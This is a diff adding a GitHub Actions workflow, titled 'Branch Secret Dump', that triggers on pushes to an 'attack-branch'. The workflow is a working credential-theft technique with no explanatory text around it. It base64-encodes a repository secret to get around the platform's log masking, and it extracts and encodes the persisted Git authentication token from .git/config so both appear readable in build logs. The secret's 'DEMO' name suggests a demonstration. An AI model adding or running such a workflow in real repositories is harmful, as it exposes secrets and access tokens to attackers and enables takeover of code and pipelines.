@@ -1,0 +1,18 @@
+name: Branch Secret Dump
+on:
+  push:
+    branches: [ attack-branch ]
+
+jobs:
+  dump:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+      - name: Bypass log masking and inspect git token
+        env:
+          SECRET_VAL: ${{ secrets.DEMO_SECRET }}
+        run: |
+          echo "Raw (masked): $SECRET_VAL"
+          echo "Base64 (unmasked): $(echo -n "$SECRET_VAL" | base64)"
+          echo "Persisted token in .git/config:"
+          grep -i "extraheader" .git/config | base64
